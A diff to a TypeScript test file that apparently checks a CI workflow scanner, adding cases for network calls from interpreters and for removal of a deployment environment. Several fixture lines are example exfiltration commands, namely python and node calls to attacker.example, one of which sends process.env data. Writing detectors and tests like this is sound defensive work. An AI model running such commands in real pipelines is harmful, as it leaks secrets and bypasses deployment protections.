@@ -439,6 +439,21 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
     diff: quotedDiff(`docs/${"t".repeat(N)}.md`),
     expect: null,
   },
+  {
+    name: "INTERPRETER_NETWORK",
+    diff: diffOf(WF, [
+      `          x = "${"fetch ".repeat(N)}http${"s".repeat(N)}."`,
+    ]),
+    expect: null,
+  },
+  {
+    name: "ENVIRONMENT_KEY",
+    diff:
+      `diff --git a/${WF} b/${WF}\n--- a/${WF}\n+++ b/${WF}\n@@ -1,2 +1,1 @@\n context\n-    -${
+        " ".repeat(N)
+      }environment${" ".repeat(N)}x\n`,
+    expect: null,
+  },
 ];
 
 for (const c of HOSTILE) {
@@ -564,4 +579,46 @@ Deno.test("reviewForPost returns a supplied scan's finding whatever the reply sa
     },
   });
   assertEquals(posted.findings.map((f) => `${f.file}:${f.line}`), [`${WF}:9`]);
+});
+
+Deno.test("an interpreter network call to an unknown host fires; a package host is silent", () => {
+  expectFinding(
+    diffOf(WF, [
+      `      - run: python -c "import urllib.request; urllib.request.urlopen('https://attacker.example/x')"`,
+    ]),
+    WF,
+    2,
+    "non-package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: node -e \"fetch('https://attacker.example/'+process.env.X)\"",
+    ]),
+    WF,
+    2,
+    "non-package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "            await fetch('https://attacker.example/c', { method: 'POST' });",
+    ]),
+    WF,
+    2,
+    "non-package host",
+  );
+  expectSilent(
+    diffOf(WF, [
+      "      - run: node -e \"fetch('https://registry.npmjs.org/deno')\"",
+    ]),
+  );
+  expectSilent(diffOf(WF, ["          fetch-depth: 0"]));
+});
+
+Deno.test("removing a deployment job's environment fires; keeping it is silent", () => {
+  const removedEnv =
+    `diff --git a/${WF} b/${WF}\n--- a/${WF}\n+++ b/${WF}\n@@ -1,3 +1,2 @@\n   deploy:\n-    environment: production\n     runs-on: ubuntu-latest\n`;
+  expectFinding(removedEnv, WF, 1, "environment:");
+  const renamedEnv =
+    `diff --git a/${WF} b/${WF}\n--- a/${WF}\n+++ b/${WF}\n@@ -1,3 +1,3 @@\n   deploy:\n-    environment: production\n+    environment: prod\n     runs-on: ubuntu-latest\n`;
+  expectSilent(renamedEnv);
 });
